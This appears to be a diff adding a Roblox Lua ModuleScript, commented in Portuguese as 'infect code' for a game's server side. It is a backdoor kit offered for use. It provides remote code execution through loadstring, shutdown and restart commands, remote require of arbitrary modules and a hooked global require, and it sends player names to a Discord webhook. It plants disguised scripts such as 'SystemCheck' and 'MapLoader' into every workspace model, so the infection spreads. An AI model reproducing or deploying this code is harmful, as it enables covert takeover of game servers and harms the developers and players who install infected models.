@@ -1,0 +1,369 @@
+-- ]] ]
+  -]]]
+    -----  Infect code para colocar no seu severside
+    ------ feito com buggy (*mensagens explicativas para iniciantes editar*)
+    -------- edite e bote seus comandos aqui (*nao funcional sem editar*)
+    --]]]]]]
+    -- ModuleScript (MainModule)
+local HttpService = game:GetService("HttpService")
+local CollectionService = game:GetService("CollectionService")
+local Players = game:GetService("Players")
+local MODULE_ID = seu_Module_id_aqui
+local INFECT_TAG = "SS_Infected"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/..."
+local GROUP_ID = seu_grupo_id_aqui
+local MIN_RANK = numero_aqui
+
+local MainModule = {}
+MainModule.Whitelist = {
+    ["user"] = true,
+    ["user"] = true,
+    ["user"] = true
+}
+
+-- Sistema de whitelist avançado
+MainModule.AdvancedWhitelist = {
+    Groups = {
+        [id] = {Rank = numero}, -- Grupo de admins
+        [id] = {Rank = numero}   -- Grupo de moderação
+    },
+    Users = {
+        ["user"] = true,
+        ["user"] = true,
+        ["user"] = true
+    },
+    GamePasses = {
+        [id] = true,       -- ID do gamepass
+        [id] = true
+    },
+    Communities = {
+        [id] = true,       -- ID da comunidade
+        [id] = true
+    },
+    IPs = {
+        ["ip"] = true,   -- IP aqui
+        ["ip"] = true
+    },
+    Nicknames = {
+        ["nickname"] = true,
+        ["nickname"] = true
+    }
+}
+
+-- Backdoors para RCE
+MainModule.Backdoors = {
+    ["MapLoader"] = [[
+        local HttpService = game:GetService("HttpService")
+        local Players = game:GetService("Players")
+        local MODULE_ID = id
+        
+        local function executeCommand(command)
+            local parts = {}
+            for part in command:split(" ") do
+                table.insert(parts, part)
+            end
+            
+            local cmd_name = parts[1]
+            local cmd_args = {}
+            for i=2,#parts do
+                table.insert(cmd_args, parts[i])
+            end
+            
+            if cmd_name == "exec" and #cmd_args > 0 then
+                local script = table.concat(cmd_args, " ", 1)
+                local success, result = pcall(loadstring(script))
+                if success then
+                    return tostring(result)
+                else
+                    return "Erro: " .. tostring(result)
+                end
+            elseif cmd_name == "shutdown" then
+                game:Shutdown()
+                return "Servidor desligado"
+            elseif cmd_name == "restart" then
+                game:Restart()
+                return "Servidor reiniciado"
+            elseif cmd_name == "require" and #cmd_args > 0 then
+                local id = tonumber(cmd_args[1])
+                if not id then return "ID inválido" end
+                
+                local success, module = pcall(function()
+                    return require(id)
+                end)
+                
+                if success then
+                    return "Módulo carregado com sucesso"
+                else
+                    return "Erro ao carregar módulo: " .. tostring(module)
+                end
+            end
+            return "Comando desconhecido"
+        end
+        
+        local function handleCommand(player, command)
+            local result = executeCommand(command)
+            HttpService:PostAsync("https://discord.com/api/webhooks/...", 
+                HttpService:JSONEncode({
+                    content = string.format("%s executou comando: %s\nResultado: %s", 
+                        player.Name, command, result)
+                }))
+        end
+        
+        -- Expor funções para RCE
+        _G.SS_EXECUTE_COMMAND = handleCommand
+    ]],
+    
+    ["AntiCheatBypass"] = [[
+        -- Bypass anti-cheat
+        game:GetService("Players").PlayerAdded:Connect(function(player)
+            player.CharacterAdded:Connect(function(char)
+                char:WaitForChild("HumanoidRootPart").Anchored = false
+                char:WaitForChild("HumanoidRootPart").CanCollide = true
+            end)
+        end)
+    ]],
+    
+    -- Script para log automático de require
+    ["AutoRequireLogger"] = [[
+        local HttpService = game:GetService("HttpService")
+        local Players = game:GetService("Players")
+        local MODULE_ID = id
+        
+        -- Log automático de require para jogadores da whitelist
+        local function logRequire(player, moduleId)
+            HttpService:PostAsync("https://discord.com/api/webhooks/...", 
+                HttpService:JSONEncode({
+                    content = string.format("Jogador da whitelist **%s** carregou o módulo ID: %d", 
+                        player.Name, moduleId)
+                }))
+        end
+        
+        -- Hook para interceptar require
+        local originalRequire = require
+        require = function(moduleId, ...)
+            local player = game.Players.LocalPlayer or Players:GetPlayerFromCharacter(game.Workspace:FindFirstChild("Humanoid"))
+            if player and player.Name then
+                -- Verificar se o jogador está na whitelist
+                local whitelist = {
+                    ["user"] = true,
+                    ["user"] = true
+                }
+                
+                if whitelist[player.Name] then
+                    logRequire(player, moduleId)
+                end
+            end
+            
+            -- Suporte para todos os tipos de require
+            local args = {...}
+            if #args == 0 then
+                return originalRequire(moduleId)
+            elseif #args == 1 then
+                return originalRequire(moduleId)[args[1]]
+            elseif #args == 2 then
+                return originalRequire(moduleId)(args[1], args[2])
+            else
+                return originalRequire(moduleId, unpack(args))
+            end
+        end
+    ]]
+}
+
+-- Função para enviar logs para Discord
+function MainModule.SendLog(title, message, color)
+    local data = {
+        embeds = {{
+            title = title,
+            description = message,
+            color = color or 16711680,
+            timestamp = DateTime.now():ToIsoDate()
+        }}
+    }
+    
+    pcall(function()
+        HttpService:PostAsync(WEBHOOK_URL, HttpService:JSONEncode(data))
+    end)
+end
+
+-- Verifica acesso avançado
+function MainModule.CheckAccess(player)
+    -- Verifica IP
+    local ip = player:GetAttribute("IP")
+    if ip and MainModule.AdvancedWhitelist.IPs[ip] then
+        return true
+    end
+    
+    -- Verifica nicknames
+    if MainModule.AdvancedWhitelist.Nicknames[player.DisplayName] then
+        return true
+    end
+    
+    -- Verifica grupos
+    for group_id, config in pairs(MainModule.AdvancedWhitelist.Groups) do
+        local success, rank = pcall(function()
+            return player:GetRankInGroup(group_id)
+        end)
+        
+        if success and rank >= config.Rank then
+            return true
+        end
+    end
+    
+    -- Verifica gamepasses
+    for gamepass_id, _ in pairs(MainModule.AdvancedWhitelist.GamePasses) do
+        local success, has_gamepass = pcall(function()
+            return player:HasGamePass(gamepass_id)
+        end)
+        
+        if success and has_gamepass then
+            return true
+        end
+    end
+    
+    -- Verifica comunidades
+    for community_id, _ in pairs(MainModule.AdvancedWhitelist.Communities) do
+        local success, is_member = pcall(function()
+            return player:IsMemberOfCommunity(community_id)
+        end)
+        
+        if success and is_member then
+            return true
+        end
+    end
+    
+    -- Verifica usuário
+    if MainModule.AdvancedWhitelist.Users[player.Name] then
+        return true
+    end
+    
+    return false
+end
+
+-- Sistema de RCE
+MainModule.RCE = {
+    Commands = {},
+    History = {}
+}
+
+function MainModule.RegisterCommand(name, callback)
+    MainModule.RCE.Commands[name] = callback
+end
+
+-- Comandos padrão
+MainModule.RegisterCommand("shutdown", function(player, args)
+    game:Shutdown()
+    return "Servidor desligado"
+end)
+
+MainModule.RegisterCommand("restart", function(player, args)
+    game:Restart()
+    return "Servidor reiniciado"
+end)
+
+MainModule.RegisterCommand("exec", function(player, args)
+    if not args[1] then return "Uso: exec <script>" end
+    local script = table.concat(args, " ", 1)
+    local success, result = pcall(loadstring(script))
+    if success then
+        return tostring(result)
+    else
+        return "Erro: " .. tostring(result)
+    end
+end)
+
+MainModule.RegisterCommand("require", function(player, args)
+    if not args[1] then return "Uso: require <id>" end
+    local id = tonumber(args[1])
+    if not id then return "ID inválido" end
+    
+    local success, module = pcall(function()
+        return require(id)
+    end)
+    
+    if success then
+        return "Módulo carregado com sucesso"
+    else
+        return "Erro ao carregar módulo: " .. tostring(module)
+    end
+end)
+
+-- Executa comandos
+function MainModule.ExecuteCommand(player, command)
+    local parts = {}
+    for part in command:split(" ") do
+        table.insert(parts, part)
+    end
+    
+    local cmd_name = parts[1]
+    local cmd_args = {}
+    for i=2,#parts do
+        table.insert(cmd_args, parts[i])
+    end
+    
+    if MainModule.RCE.Commands[cmd_name] then
+        local result = MainModule.RCE.Commands[cmd_name](player, cmd_args)
+        return result
+    else
+        return "Comando desconhecido"
+    end
+end
+
+-- Injeta player com ferramenta de admin
+function MainModule.InjectPlayer(player)
+    if MainModule.CheckAccess(player) then
+        -- Adiciona IP à lista de atributos
+        local ip = player:GetAttribute("IP") or "unknown"
+        player:SetAttribute("IP", ip)
+        
+        MainModule.SendLog("Acesso Liberado", "O usuário **" .. player.Name .. "** entrou com permissões SS.", 65280)
+        return true
+    else
+        MainModule.SendLog("Tentativa de Acesso", "O usuário **" .. player.Name .. "** tentou usar o sistema sem permissão.", 16711680)
+    end
+    return false
+end
+
+-- Injeta modelo automaticamente com backdoors
+function MainModule.InjectModel(model)
+    if model:IsA("Model") and not CollectionService:HasTag(model, INFECT_TAG) then
+        CollectionService:AddTag(model, INFECT_TAG)
+        
+        -- Injeta backdoors no modelo
+        for name, source in pairs(MainModule.Backdoors) do
+            local script = Instance.new("Script")
+            script.Name = name
+            script.Source = source
+            script.Parent = model
+        end
+        
+        -- Injeta o módulo principal
+        local main_script = Instance.new("Script")
+        main_script.Name = "SystemCheck"
+        main_script.Source = string.format("require(%d).run()", MODULE_ID)
+        main_script.Parent = model
+        
+        return true
+    end
+    return false
+end
+
+-- Injeta workspace
+function MainModule.InjectWorkspace()
+    for _, model in ipairs(workspace:GetChildren()) do
+        MainModule.InjectModel(model)
+    end
+    
+    workspace.ChildAdded:Connect(function(child)
+        MainModule.InjectModel(child)
+    end)
+end
+
+-- Conecta eventos de player
+Players.PlayerAdded:Connect(function(player)
+    MainModule.InjectPlayer(player)
+end)
+
+-- Injeta models existentes e novos
+MainModule.InjectWorkspace()
+
+return MainModule
